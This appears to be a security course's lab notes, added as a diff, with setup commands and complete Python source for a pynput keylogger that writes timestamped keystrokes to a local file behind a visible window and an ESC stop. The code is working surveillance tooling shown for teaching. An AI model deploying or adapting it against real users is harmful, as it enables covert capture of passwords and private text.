@@ -1,0 +1,36 @@
+Experiment 7 — Python Keylogger: pynput + tkinter (Week 2)
+
+# Isolated VM + explicit consent; dummy text only; ESC stops
+
+python3 -m venv keylogger-env
+source keylogger-env/bin/activate
+pip install pynput
+# If tkinter missing:
+sudo apt install -y python3-tk
+
+nano keylogger.py
+# Code:
+# Lab keylogger (pynput + tkinter) - start
+from datetime import datetime
+import tkinter as tk
+from pynput import keyboard
+def on_press(key):
+    if key == keyboard.Key.esc: return False
+    k = getattr(key, "char", None) or str(key).replace("Key.", "")
+    with open("keylog.txt", "a", encoding="utf-8") as f:
+        f.write(f"{datetime.now():%Y-%m-%d %H:%M:%S}  {k}\n")
+root = tk.Tk(); root.title("Lab Keylogger")
+tk.Label(root, text="Logging keys - press ESC to stop").pack(padx=20, pady=20)
+listener = keyboard.Listener(on_press=on_press); listener.start()
+root.protocol("WM_DELETE_WINDOW", lambda: (listener.stop(), root.destroy()))
+def check_stop():
+    if listener.running: root.after(100, check_stop)
+    else: root.destroy()
+root.after(100, check_stop); root.mainloop(); listener.join()
+# Lab keylogger (pynput + tkinter) - end
+
+python keylogger.py
+# Type dummy text (e.g. hello 123); press ESC to stop
+
+cat keylog.txt
+deactivate
